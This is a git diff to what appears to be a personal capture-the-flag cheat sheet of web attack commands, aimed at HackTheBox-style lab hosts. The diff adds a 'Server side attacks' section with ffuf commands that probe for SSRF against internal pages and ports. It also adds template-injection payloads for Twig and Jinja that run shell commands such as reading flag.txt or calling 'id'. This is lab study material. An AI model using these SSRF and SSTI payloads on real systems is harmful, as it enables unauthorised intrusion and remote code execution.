@@ -9,7 +9,7 @@
 - SQLi 
 - Command injection 
 - File uploads 
-- Server-side attacks 
+- [Server-side attacks](#server-side-attacks) 
 - Brute forcing 
 - [Authentication](#authentication) 
 - Web attacks 
@@ -30,6 +30,19 @@ echo "{{IP}} hidden.fuzzing_fun.htb" | sudo tee -a /etc/hosts
 ffuf -u http://fuzzing_fun.htb:39091 -H "Host: FUZZ.fuzzing_fun.htb:39091" -w /usr/share/seclists/Discovery/Web-Content/common.txt -fc 403,404
 ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u http://hidden.fuzzing_fun.htb:39091/godeep/FUZZ -e .php,.html,.txt,.bak,.js -v -recursion
 ```
+
+---- 
+
+#### Server side attacks 
+
+```bash 
+ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-small-words.txt -u {{IP}} -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "api=http://127.0.0.1/FUZZ.php" -fr "Server at 127.0.0.1 Port 80" # Check pages 
+ffuf -w ./numbers.txt -u {{IP}}/ -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "api=http://127.0.0.1:FUZZ" -fr "Couldn't connect to server" # Check ports 
+```
+
+In burp | browser = `api=http://truckapi.htb/?id%3D{{['cat${IFS}/flag.txt']|filter('system')}}` for Twig 
+
+Or `{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}` for Jinja 
 
 ---- 
 
